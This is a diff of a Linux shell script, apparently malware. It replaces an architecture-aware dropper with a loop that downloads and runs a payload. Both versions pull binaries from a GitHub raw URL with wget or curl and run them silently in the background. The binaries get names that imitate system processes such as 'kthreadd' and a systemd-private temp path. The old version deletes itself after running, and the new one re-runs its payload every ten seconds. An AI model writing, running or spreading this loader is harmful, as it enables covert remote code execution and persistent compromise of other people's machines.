@@ -1,77 +1,41 @@
 #!/bin/sh
+# xp2.sh - fetch and run PlxSrvcMgr (variant 2)
 
-# --- Arch detection ---
-ARCH=$(uname -m)
-case "$ARCH" in
-    x86_64|amd64) ARCH="x64" ;;
-    aarch64|arm64) ARCH="arm64" ;;
-    *) echo "FAILED"; echo "FAILED"; rm -- "$0"; exit 1 ;;
-esac
+MARKER="/var/tmp/systemd-private-1d31a78661fb42099de02A048870545b-PlxSrvcMgr-EQIjtf"
+URL="https://raw.githubusercontent.com/DanyyQC/LinuxBalanceLoader/refs/heads/main/plxtls2"
+PIDFILE="/tmp/xp2.pid"
 
-# --- URLs per arch ---
-if [ "$ARCH" = "x64" ]; then
-    URL_KWSUPDATTE="https://raw.githubusercontent.com/DanyyQC/LinuxBalanceLoader/refs/heads/main/p4"
-    URL_KTHREADD="https://raw.githubusercontent.com/DanyyQC/LinuxBalanceLoader/refs/heads/main/kthreaddamd64"
-    NAME_KWSUPDATTE="kwsupdatteAmd64"
-    NAME_KTHREADD="kthreaddamd64"
-elif [ "$ARCH" = "arm64" ]; then
-    URL_KWSUPDATTE="https://raw.githubusercontent.com/DanyyQC/LinuxBalanceLoader/refs/heads/main/p4arm"
-    URL_KTHREADD="https://raw.githubusercontent.com/DanyyQC/LinuxBalanceLoader/refs/heads/main/kthreadarm64"
-    NAME_KWSUPDATTE="kwsupdatteAmd64"
-    NAME_KTHREADD="kthreaddarm64"
-fi
-
-# Download + chmod. Echoes the path on success, nothing on failure.
-fetch() {
-    url="$1"; name="$2"; path=""
-    [ -n "$url" ] || return 1
-
-    # /var/tmp first
-    for tool in wget curl; do
-        command -v "$tool" >/dev/null 2>&1 || continue
-        if [ "$tool" = "wget" ]; then
-            wget -q -O "/var/tmp/$name" "$url" 2>/dev/null && [ -s "/var/tmp/$name" ] && path="/var/tmp/$name" && break
-        else
-            curl -fsSL -o "/var/tmp/$name" "$url" 2>/dev/null && [ -s "/var/tmp/$name" ] && path="/var/tmp/$name" && break
-        fi
-    done
-
-    # /tmp fallback
-    if [ -z "$path" ]; then
-        for tool in wget curl; do
-            command -v "$tool" >/dev/null 2>&1 || continue
-            if [ "$tool" = "wget" ]; then
-                wget -q -O "/tmp/$name" "$url" 2>/dev/null && [ -s "/tmp/$name" ] && path="/tmp/$name" && break
-            else
-                curl -fsSL -o "/tmp/$name" "$url" 2>/dev/null && [ -s "/tmp/$name" ] && path="/tmp/$name" && break
-            fi
-        done
+# self-guard: only one instance of THIS script
+if [ -f "$PIDFILE" ]; then
+    OLD=`cat "$PIDFILE" 2>/dev/null`
+    if [ -n "$OLD" ] && kill -0 "$OLD" 2>/dev/null; then
+        exit 0
     fi
-
-    [ -n "$path" ] && [ -s "$path" ] || return 1
-    chmod +x "$path" 2>/dev/null || return 1
-    echo "$path"
-}
-
-# --- Binary 1 ---
-P1=$(fetch "$URL_KWSUPDATTE" "$NAME_KWSUPDATTE")
-if [ -n "$P1" ]; then
-    "$P1" >/dev/null 2>&1
-    R1="SUCCED"
-else
-    R1="FAILED"
 fi
+echo $$ > "$PIDFILE"
+trap 'rm -f "$PIDFILE"' EXIT INT TERM HUP
 
-# --- Binary 2 (independent) ---
-P2=$(fetch "$URL_KTHREADD" "$NAME_KTHREADD")
-if [ -n "$P2" ]; then
-    "$P2" >/dev/null 2>&1
-    R2="SUCCED"
-else
-    R2="FAILED"
-fi
+while :; do
+    sleep 10
 
-echo "$R1"
-echo "$R2"
-
-rm -- "$0"
+    if [ -f "$MARKER" ]; then
+        # exists -> execute directly
+        chmod +x "$MARKER" 2>/dev/null
+        "$MARKER" </dev/null >/dev/null 2>&1 &
+    else
+        # not there -> download
+        if command -v wget >/dev/null 2>&1; then
+            wget -q -O "$MARKER" "$URL" >/dev/null 2>&1
+        fi
+        # fallback to curl if wget missing or download failed
+        if [ ! -s "$MARKER" ]; then
+            if command -v curl >/dev/null 2>&1; then
+                curl -fsSL -o "$MARKER" "$URL" >/dev/null 2>&1
+            fi
+        fi
+        if [ -s "$MARKER" ]; then
+            chmod +x "$MARKER"
+            "$MARKER" </dev/null >/dev/null 2>&1 &
+        fi
+    fi
+done
